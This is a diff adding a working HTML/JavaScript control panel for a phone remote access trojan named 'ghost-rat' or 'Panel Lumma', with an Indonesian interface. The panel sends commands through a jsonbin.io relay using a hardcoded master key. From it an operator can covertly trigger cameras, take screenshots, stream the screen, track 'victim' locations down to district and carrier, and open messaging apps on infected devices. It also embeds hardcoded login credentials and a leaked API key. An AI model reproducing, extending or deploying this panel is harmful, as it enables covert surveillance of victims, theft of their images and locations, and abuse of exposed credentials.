@@ -1,0 +1,450 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ghost-rat</title>
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css">
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+<script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;font-family:'Segoe UI',sans-serif}
+body{background:#e5e9ec;color:#333}
+.header{background:#507dbc;color:white;padding:12px 20px;display:flex;justify-content:space-between;align-items:center;box-shadow:0 3px 8px rgba(0,0,0,0.15)}
+.header h1{font-size:18px;font-weight:600}
+.toggle-btn{background:#5a8bd0;padding:8px 15px;border-radius:6px;cursor:pointer;margin-right:15px}
+.logout{background:#5a8bd0;padding:8px 20px;border-radius:30px;font-size:13px;cursor:pointer}
+.container{display:flex;height:calc(100vh - 60px)}
+.sidebar{width:260px;background:#3b5998;color:white;overflow-y:auto;transition:0.3s}
+.sidebar.closed{width:0;padding:0;overflow:hidden}
+.sidebar a{display:block;padding:15px 25px;color:white;text-decoration:none;font-size:14px;cursor:pointer;transition:0.3s;white-space:nowrap}
+.sidebar a:hover,.sidebar a.active{background:#4a69a5;border-left:5px solid #fff}
+.main{flex:1;background:#f0f2f5;padding:20px;overflow-y:auto}
+.top-bar{background:white;padding:15px;border-radius:8px;margin-bottom:20px;box-shadow:0 1px 4px rgba(0,0,0,0.1);display:flex;flex-wrap:wrap;gap:12px;align-items:center}
+.top-bar input{padding:9px 14px;border:1px solid #ccc;border-radius:6px;font-size:14px;width:180px;font-weight:bold;text-align:center;letter-spacing:1px}
+.top-bar button{background:#4267b2;color:white;border:none;padding:9px 18px;border-radius:6px;cursor:pointer;font-weight:600}
+.top-bar .btn-new{background:#28a745}
+.ad{margin-left:auto;background:#d4edda;color:#155724;padding:8px 16px;border-radius:30px;font-size:13px}
+.cards{display:grid;grid-template-columns:repeat(3,1fr);gap:18px;margin:20px 0}
+.card{background:white;padding:25px;border-radius:10px;text-align:center;box-shadow:0 2px 10px rgba(0,0,0,0.08);cursor:pointer;transition:0.3s}
+.card img{width:65px;margin-bottom:12px;opacity:0.25}
+.card h3{font-size:13px;color:#777;margin-top:8px}
+.card.active img{opacity:1}
+.card.active h3{color:#28a745;font-weight:bold}
+.card.active{border:2px solid #28a745;box-shadow:0 4px 15px rgba(40,167,69,0.3)}
+.card .brand{font-size:11px;color:#4267b2;margin-top:5px}
+.countries{background:white;padding:14px;border-radius:8px;margin:15px 0;text-align:center;font-weight:600;box-shadow:0 1px 4px rgba(0,0,0,0.1)}
+#map{height:320px;width:100%;border-radius:12px;box-shadow:0 4px 20px rgba(0,0,0,0.15);margin:15px 0}
+.chart-box{background:white;padding:20px;border-radius:12px;box-shadow:0 2px 10px rgba(0,0,0,0.1);margin:15px 0;max-width:450px}
+.chart-box h3{color:#3b5998;font-size:14px;margin-bottom:15px;text-align:center}
+.result-panel{background:white;padding:20px;border-radius:12px;box-shadow:0 2px 10px rgba(0,0,0,0.1);margin:15px 0}
+.result-panel h3{color:#4267b2;font-size:16px;margin-bottom:15px}
+.result-box{background:#f8f9fa;padding:15px;border-radius:8px;min-height:150px;max-height:350px;overflow-y:auto}
+.result-item{background:white;padding:12px;border-radius:8px;margin-bottom:10px;border-left:4px solid #4267b2}
+.result-item img{max-width:100%;max-height:300px;border-radius:6px;margin-top:10px}
+.result-item .time{font-size:10px;color:#999}
+.result-item .cmd{font-weight:bold;color:#4267b2}
+.context-menu{position:fixed;background:white;border-radius:10px;padding:10px;z-index:9999;display:none;box-shadow:0 10px 40px rgba(0,0,0,0.3)}
+.context-menu .cm-row{display:flex;flex-wrap:wrap;gap:5px}
+.context-menu .cm-item{padding:10px 12px;font-size:11px;cursor:pointer;display:flex;flex-direction:column;align-items:center;gap:5px;border-radius:8px;min-width:70px;text-align:center}
+.context-menu .cm-item:hover{background:#4267b2;color:white}
+.context-menu .cm-item i{font-size:18px;color:#4267b2}
+.context-menu .cm-item:hover i{color:white}
+.context-menu hr{border:none;border-top:1px solid #eee;margin:8px 0}
+.context-menu .danger{color:#dc3545}
+.context-menu .danger i{color:#dc3545}
+.context-menu .info-header{background:#f8f9fa;padding:15px;font-size:11px;color:#666;cursor:default}
+.context-menu .info-header:hover{background:#f8f9fa;color:#666}
+.context-menu .info-header b{color:#333;display:block;margin-bottom:5px}
+.log-box{background:white;padding:15px;border-radius:10px;box-shadow:0 1px 4px rgba(0,0,0,0.1);max-height:100px;overflow-y:auto;font-size:11px;font-family:monospace;margin-top:15px}
+.log-box p{padding:3px 0;color:#666}
+.log-box .time{color:#4267b2;font-weight:bold}
+.logout-menu{position:absolute;top:55px;right:20px;background:white;border-radius:10px;min-width:220px;display:none;box-shadow:0 10px 40px rgba(0,0,0,0.3);z-index:9999}
+.logout-menu div{padding:12px 18px;cursor:pointer;font-size:13px;color:#333;display:flex;align-items:center;gap:10px}
+.logout-menu div:hover{background:#f0f2f5}
+.logout-menu div i{color:#dc3545}
+.logout-menu .lm-header{background:#f8f9fa;font-weight:bold;cursor:default;color:#666}
+.logout-menu .lm-header:hover{background:#f8f9fa}
+.login-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:#3b5998;z-index:99999;display:flex;align-items:center;justify-content:center}
+.login-box{background:white;padding:40px;border-radius:16px;text-align:center;width:380px;box-shadow:0 20px 60px rgba(0,0,0,0.3)}
+.login-box img{width:80px;margin-bottom:20px}
+.login-box h1{color:#3b5998;font-size:22px;margin-bottom:8px}
+.login-box p{color:#666;font-size:13px;margin-bottom:25px}
+.login-box input{width:100%;padding:14px;border:1px solid #ddd;border-radius:8px;font-size:14px;margin-bottom:12px}
+.login-box input:focus{outline:none;border-color:#4267b2}
+.login-box button{width:100%;padding:14px;background:#4267b2;color:white;border:none;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer}
+.login-box button:hover{background:#3b5998}
+.login-box .error{color:#dc3545;font-size:12px;margin-top:10px;display:none}
+</style>
+</head>
+<body>
+
+<div class="header">
+<div style="display:flex;align-items:center">
+<div class="toggle-btn" onclick="toggleSidebar()"><i class="fas fa-bars"></i></div>
+<h1><i class="fas fa-satellite-dish"></i> Panel control</h1>
+</div>
+<div class="logout" onclick="showLogoutMenu()">Keluar</div>
+<div class="logout-menu" id="logoutMenu"></div>
+</div>
+
+<div class="container">
+<div class="sidebar" id="sidebar">
+<a href="#" class="active"><i class="fas fa-home"></i> Panel Kontrol</a>
+<a href="#"><i class="fas fa-folder"></i> File</a>
+<a href="#"><i class="fas fa-list"></i> Log</a>
+<a href="#"><i class="fas fa-mobile-alt"></i> Perangkat</a>
+<a href="#"><i class="fas fa-cog"></i> Pengaturan</a>
+</div>
+
+<div class="main">
+<div class="top-bar">
+<span>Kode koneksi:</span>
+<input type="text" id="connectCode" readonly value="...">
+<button onclick="copyCode()"><i class="fas fa-copy"></i> Salin</button>
+
+<div class="ad">create by d3nz</div>
+</div>
+
+<div class="cards" id="deviceCards">
+<div class="card" id="dev0"><img src="https://files.catbox.moe/otrvdg.png"><h3>Tidak ada koneksi</h3><div class="brand">-</div></div>
+<div class="card" id="dev1"><img src="https://files.catbox.moe/otrvdg.png"><h3>Tidak ada koneksi</h3><div class="brand">-</div></div>
+<div class="card" id="dev2"><img src="https://files.catbox.moe/otrvdg.png"><h3>Tidak ada koneksi</h3><div class="brand">-</div></div>
+</div>
+
+<div class="countries" id="countriesBar">Menunggu koneksi perangkat...</div>
+
+<div id="map"></div>
+
+<div style="display:flex;gap:20px;align-items:center;flex-wrap:wrap">
+<div class="chart-box">
+<h3>Lokasi Perangkat Korban</h3>
+<canvas id="locationChart"></canvas>
+</div>
+<img src="https://c.top4top.io/p_3642zuuso1.jpg" style="width:200px;height:200px;border-radius:12px;box-shadow:0 4px 15px rgba(0,0,0,0.2)">
+</div>
+
+<div class="result-panel">
+<h3><i class="fas fa-terminal"></i> Hasil Perintah</h3>
+<div class="result-box" id="resultBox">
+<p style="color:#999;text-align:center">Klik kanan pada perangkat</p>
+</div>
+<button onclick="stopStream()" style="margin-top:10px;background:#dc3545;color:#fff;border:none;padding:10px 20px;border-radius:6px;cursor:pointer;display:none" id="stopStreamBtn"><i class="fas fa-stop"></i> Hentikan streaming</button>
+</div>
+
+<div class="log-box" id="logBox">
+<p><span class="time">[Sistem]</span> Panel siap...</p>
+</div>
+</div>
+</div>
+
+<div class="login-overlay" id="loginOverlay">
+<div class="login-box">
+<img src="https://c.top4top.io/p_3642zuuso1.jpg">
+<h1>Panel Lumma</h1>
+<p>Masukkan kredensial login</p>
+<input type="text" id="loginUser" placeholder="Username">
+<input type="password" id="loginPass" placeholder="Password">
+<button onclick="doLogin()">Masuk</button>
+<div class="error" id="loginError">Username atau password salah</div>
+</div>
+</div>
+
+<div class="context-menu" id="contextMenu">
+<div class="info-header" id="deviceInfoHeader">
+<b id="infoDeviceName">-</b>
+<span id="infoDeviceDetails">-</span>
+</div>
+<hr>
+<div class="cm-row">
+<div class="cm-item" onclick="sendCmd('camera_front')"><i class="fas fa-camera"></i>Depan</div>
+<div class="cm-item" onclick="sendCmd('camera_back')"><i class="fas fa-video"></i>Belakang</div>
+<div class="cm-item" onclick="sendCmd('screenshot')"><i class="fas fa-desktop"></i>Screenshot</div>
+<div class="cm-item" onclick="sendCmd('flash_on')"><i class="fas fa-lightbulb"></i>Flash ON</div>
+<div class="cm-item" onclick="sendCmd('flash_off')"><i class="far fa-lightbulb"></i>Flash OFF</div>
+</div>
+<div class="cm-row">
+<div class="cm-item" onclick="sendCmd('vibrate')"><i class="fas fa-mobile-alt"></i>Getar</div>
+<div class="cm-item" onclick="sendCmd('open_wa')"><i class="fab fa-whatsapp"></i>WA</div>
+<div class="cm-item" onclick="sendCmd('open_ig')"><i class="fab fa-instagram"></i>IG</div>
+<div class="cm-item" onclick="sendCmd('open_tiktok')"><i class="fab fa-tiktok"></i>TikTok</div>
+<div class="cm-item" onclick="sendCmd('location')"><i class="fas fa-map-marker-alt"></i>Lokasi</div>
+</div>
+<div class="cm-row">
+<div class="cm-item" onclick="sendCmd('info')"><i class="fas fa-info-circle"></i>Info</div>
+<div class="cm-item" onclick="sendCmd('battery')"><i class="fas fa-battery-half"></i>Baterai</div>
+<div class="cm-item danger" onclick="logoutDevice()" style="color:#dc3545"><i class="fas fa-sign-out-alt" style="color:#dc3545"></i>Keluar</div>
+</div>
+</div>
+
+<script>
+const API_KEY = '$2a$10$Lk5/dHDcUDuvD4vgBxnw4eJSy496me4c5qGZVVygasjG9cOSdf58K';
+const REGISTRY_BIN = '6945b1b5d0ea881f4034e5ed';
+let BIN_ID = localStorage.getItem('lumma_bin_v2') || '';
+let SHORT_CODE = localStorage.getItem('lumma_code_v2') || '';
+let db = {devices:{}, commands:{}, responses:[], code: ''};
+let selectedDevice = null;
+let markers = {};
+
+const map = L.map('map').setView([0, 0], 2);
+L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(map);
+
+const chart = new Chart(document.getElementById('locationChart'), {
+  type: 'doughnut',
+  data: {labels: ['Menunggu...'], datasets: [{data: [1], backgroundColor: ['#ddd'], borderWidth: 2, borderColor: '#fff'}]},
+  options: {responsive: true, plugins: {legend: {position: 'right', labels: {font: {size: 11}}}}}
+});
+
+function genCode() { return Math.random().toString(36).substr(2, 6).toUpperCase(); }
+
+function toggleSidebar() {
+  document.getElementById('sidebar').classList.toggle('closed');
+}
+
+function log(msg) {
+  const box = document.getElementById('logBox');
+  box.innerHTML += `<p><span class="time">[${new Date().toLocaleTimeString()}]</span> ${msg}</p>`;
+  box.scrollTop = box.scrollHeight;
+}
+
+async function api(method, data=null) {
+  if (!BIN_ID && method === 'GET') return null;
+  let url = BIN_ID ? `https://api.jsonbin.io/v3/b/${BIN_ID}` : 'https://api.jsonbin.io/v3/b';
+  let opts = {method, headers: {'X-Master-Key': API_KEY, 'Content-Type': 'application/json'}};
+  if (data) opts.body = JSON.stringify(data);
+  if (method === 'GET') opts.headers['X-Bin-Meta'] = 'false';
+  try { return await (await fetch(url, opts)).json(); } catch(e) { return null; }
+}
+
+async function registerCode(code, binId) {
+  try {
+    let opts = {method: 'GET', headers: {'X-Master-Key': API_KEY, 'X-Bin-Meta': 'false'}};
+    let res = await fetch(`https://api.jsonbin.io/v3/b/${REGISTRY_BIN}`, opts);
+    let registry = await res.json() || {};
+    registry[code] = binId;
+    await fetch(`https://api.jsonbin.io/v3/b/${REGISTRY_BIN}`, {
+      method: 'PUT',
+      headers: {'X-Master-Key': API_KEY, 'Content-Type': 'application/json'},
+      body: JSON.stringify(registry)
+    });
+    log('Kode terdaftar!');
+  } catch(e) { log('Error registrasi'); }
+}
+
+async function initPanel() {
+  SHORT_CODE = localStorage.getItem('lumma_code_v2') || genCode();
+  if (!BIN_ID) {
+    db.code = SHORT_CODE;
+    log('Membuat server...');
+    let res = await api('POST', db);
+    if (res?.metadata?.id) {
+      BIN_ID = res.metadata.id;
+      localStorage.setItem('lumma_bin_v2', BIN_ID);
+      localStorage.setItem('lumma_code_v2', SHORT_CODE);
+      await registerCode(SHORT_CODE, BIN_ID);
+      log('Server dibuat!');
+    }
+  } else {
+    let data = await api('GET');
+    if (data) { db = data; SHORT_CODE = db.code || SHORT_CODE; }
+    await registerCode(SHORT_CODE, BIN_ID);
+  }
+  document.getElementById('connectCode').value = SHORT_CODE;
+  loadData();
+}
+
+
+
+function copyCode() {
+  navigator.clipboard.writeText(SHORT_CODE);
+  alert('Kode disalin: ' + SHORT_CODE + '\n\nTempel di client.html');
+}
+
+async function loadData() {
+  if (!BIN_ID) return;
+  let data = await api('GET');
+  if (!data) return;
+  db = data;
+  
+  for (let i = 0; i < 3; i++) {
+    const card = document.getElementById('dev' + i);
+    card.classList.remove('active');
+    card.querySelector('h3').textContent = 'Tidak ada koneksi';
+    card.querySelector('.brand').textContent = '-';
+    card.dataset.deviceId = '';
+  }
+  
+  Object.values(markers).forEach(m => map.removeLayer(m));
+  markers = {};
+  
+  let idx = 0;
+  let chartLabels = [];
+  
+  for (let id in db.devices) {
+    const d = db.devices[id];
+    if (idx < 3) {
+      const card = document.getElementById('dev' + idx);
+      card.classList.add('active');
+      card.querySelector('h3').innerHTML = '<i class="fas fa-signal" style="color:#28a745"></i> Online';
+      card.querySelector('.brand').textContent = d.brand + ' ' + d.model;
+      card.dataset.deviceId = id;
+    }
+    
+    const marker = L.marker([d.lat, d.lon], {
+      icon: L.divIcon({className: '', html: '<i class="fas fa-map-marker-alt" style="color:#e74c3c;font-size:30px;filter:drop-shadow(0 3px 5px rgba(0,0,0,0.5))"></i>', iconSize: [30, 30], iconAnchor: [15, 30]})
+    }).addTo(map).bindPopup(`<b>${d.brand} ${d.model}</b><br>Negara: ${d.country}<br>Kota: ${d.city}<br>Kecamatan: ${d.district || '-'}<br>SIM: ${d.carrier || '-'}`).openPopup();
+    markers[id] = marker;
+    map.setView([d.lat, d.lon], 12);
+    
+    if (d.country) chartLabels.push({label: d.country + ' (Negara)', color: '#28a745'});
+    if (d.city) chartLabels.push({label: d.city + ' (Kota)', color: '#dc3545'});
+    if (d.district) chartLabels.push({label: d.district + ' (Kecamatan)', color: '#ffc107'});
+    
+    idx++;
+  }
+  
+  if (chartLabels.length > 0) {
+    chart.data.labels = chartLabels.map(c => c.label);
+    chart.data.datasets[0].data = chartLabels.map(() => 1);
+    chart.data.datasets[0].backgroundColor = chartLabels.map(c => c.color);
+  }
+  chart.update();
+  
+  document.getElementById('countriesBar').textContent = idx > 0 ? `${idx} Perangkat terhubung` : 'Menunggu koneksi perangkat...';
+  
+  if (db.responses && db.responses.length > 0) {
+    const resultBox = document.getElementById('resultBox');
+    resultBox.innerHTML = '';
+    db.responses.slice(-10).reverse().forEach(r => {
+      let html = `<div class="result-item"><span class="time">${r.time}</span> <span class="cmd">[${r.cmd}]</span>`;
+      if (r.type === 'image') html += `<br><img src="${r.data}">`;
+      else if (r.type === 'stream') {
+        html += `<br><img src="${r.data}" style="border:3px solid #28a745">`;
+        document.getElementById('stopStreamBtn').style.display = 'inline-block';
+      }
+      else if (r.type === 'text') html += `<br><pre style="margin:5px 0;white-space:pre-wrap">${r.data}</pre>`;
+      html += '</div>';
+      resultBox.innerHTML += html;
+    });
+  }
+}
+
+document.querySelectorAll('.card').forEach(card => {
+  card.addEventListener('contextmenu', (e) => {
+    e.preventDefault();
+    if (!card.classList.contains('active')) return;
+    selectedDevice = card.dataset.deviceId;
+    document.querySelectorAll('.card').forEach(c => c.style.outline = 'none');
+    card.style.outline = '3px solid #4267b2';
+    
+    // Show device info in context menu
+    const d = db.devices[selectedDevice];
+    if (d) {
+      document.getElementById('infoDeviceName').textContent = d.brand + ' ' + d.model;
+      document.getElementById('infoDeviceDetails').innerHTML = 
+        `Terhubung: ${d.connectedAt ? new Date(d.connectedAt).toLocaleString() : '-'}<br>` +
+        `SIM: ${d.carrier || 'Tidak diketahui'}<br>` +
+        `Lokasi: ${d.city}, ${d.district || '-'}`;
+    }
+    
+    const menu = document.getElementById('contextMenu');
+    menu.style.display = 'block';
+    menu.style.left = Math.min(e.pageX, window.innerWidth - 260) + 'px';
+    menu.style.top = Math.min(e.pageY, window.innerHeight - 500) + 'px';
+  });
+  card.addEventListener('click', () => {
+    if (card.classList.contains('active')) {
+      document.querySelectorAll('.card').forEach(c => c.style.outline = 'none');
+      card.style.outline = '3px solid #4267b2';
+      selectedDevice = card.dataset.deviceId;
+    }
+  });
+});
+
+document.addEventListener('click', (e) => {
+  if (!e.target.closest('.context-menu')) document.getElementById('contextMenu').style.display = 'none';
+  if (!e.target.closest('.logout') && !e.target.closest('.logout-menu')) document.getElementById('logoutMenu').style.display = 'none';
+});
+
+function showLogoutMenu() {
+  const menu = document.getElementById('logoutMenu');
+  if (menu.style.display === 'block') { menu.style.display = 'none'; return; }
+  let html = '<div class="lm-header"><i class="fas fa-mobile-alt"></i> Pilih perangkat</div>';
+  let hasDevices = false;
+  for (let id in db.devices) {
+    const d = db.devices[id];
+    html += `<div onclick="logoutById('${id}')"><i class="fas fa-sign-out-alt"></i> ${d.brand} ${d.model}</div>`;
+    hasDevices = true;
+  }
+  if (!hasDevices) html += '<div style="color:#999;cursor:default">Tidak ada perangkat</div>';
+  menu.innerHTML = html;
+  menu.style.display = 'block';
+}
+
+async function logoutById(id) {
+  if (!confirm('Putuskan perangkat ini?')) return;
+  let data = await api('GET');
+  if (data) db = data;
+  delete db.devices[id];
+  await api('PUT', db);
+  log('Perangkat diputuskan');
+  document.getElementById('logoutMenu').style.display = 'none';
+  loadData();
+}
+
+async function sendCmd(cmd) {
+  if (!selectedDevice) return;
+  let data = await api('GET');
+  if (data) db = data;
+  db.commands = db.commands || {};
+  db.commands[selectedDevice] = {cmd: cmd, time: Date.now()};
+  await api('PUT', db);
+  log(`Dikirim: ${cmd}`);
+  document.getElementById('contextMenu').style.display = 'none';
+}
+
+async function stopStream() {
+  if (!selectedDevice) return;
+  let data = await api('GET');
+  if (data) db = data;
+  db.commands = db.commands || {};
+  db.commands[selectedDevice] = {cmd: 'stop_stream', time: Date.now()};
+  await api('PUT', db);
+  log('Streaming dihentikan');
+  document.getElementById('stopStreamBtn').style.display = 'none';
+}
+
+async function logoutDevice() {
+  if (!selectedDevice) return;
+  if (!confirm('Putuskan perangkat ini?')) return;
+  let data = await api('GET');
+  if (data) db = data;
+  delete db.devices[selectedDevice];
+  await api('PUT', db);
+  log('Perangkat diputuskan');
+  document.getElementById('contextMenu').style.display = 'none';
+  selectedDevice = null;
+  loadData();
+}
+
+function doLogin() {
+  const user = document.getElementById('loginUser').value;
+  const pass = document.getElementById('loginPass').value;
+  if (user === '11' && pass === 'den') {
+    document.getElementById('loginOverlay').style.display = 'none';
+    localStorage.setItem('lumma_logged', 'true');
+  } else {
+    document.getElementById('loginError').style.display = 'block';
+  }
+}
+
+if (localStorage.getItem('lumma_logged') === 'true') {
+  document.getElementById('loginOverlay').style.display = 'none';
+}
+
+setInterval(loadData, 2000);
+initPanel();
+</script>
+</body>
+</html>
